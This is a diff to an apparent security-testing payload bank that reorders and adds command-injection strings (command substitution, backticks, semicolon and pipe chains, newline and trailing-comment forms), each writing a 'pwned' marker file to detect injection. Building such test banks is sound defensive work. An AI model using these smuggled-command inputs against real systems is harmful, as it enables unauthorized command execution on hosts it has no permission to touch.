@@ -20,15 +20,22 @@ class Payload:
 # -- command injection ---------------------------------------------------
 # The marker file write is the out-of-band signal. Both POSIX and Windows
 # separators are included so the same bank works on either host.
+# Ordered so the payloads that fire even when the user value is the *whole*
+# command come first (substitution, trailing-comment), then the ones meant to
+# be appended to a fixed command (leading ; | &&). A smoke run (--max-payloads)
+# still catches the common case this way.
 COMMAND_INJECTION: list[Payload] = [
+    Payload("command_injection", "$(echo pwned > {marker})", "command substitution"),
+    Payload("command_injection", "`echo pwned > {marker}`", "backtick substitution"),
+    Payload("command_injection", "a; echo pwned > {marker}", "statement + chain"),
+    Payload("command_injection", "a | tee {marker}", "pipe to a writer"),
+    Payload("command_injection", "normal; echo pwned > {marker} #", "trailing comment"),
     Payload("command_injection", "; echo pwned > {marker}", "semicolon chain (sh)"),
     Payload("command_injection", "| echo pwned > {marker}", "pipe to command"),
     Payload("command_injection", "&& echo pwned > {marker}", "and-chain"),
-    Payload("command_injection", "$(echo pwned > {marker})", "command substitution"),
-    Payload("command_injection", "`echo pwned > {marker}`", "backtick substitution"),
     Payload("command_injection", "& echo pwned > {marker}", "cmd.exe background"),
     Payload("command_injection", "\n echo pwned > {marker}", "newline injection"),
-    Payload("command_injection", "normal; echo pwned > {marker} #", "trailing comment"),
+    Payload("command_injection", "$(echo pwned| tee {marker})", "substitution + pipe"),
 ]
 
 # -- path traversal (read) -----------------------------------------------
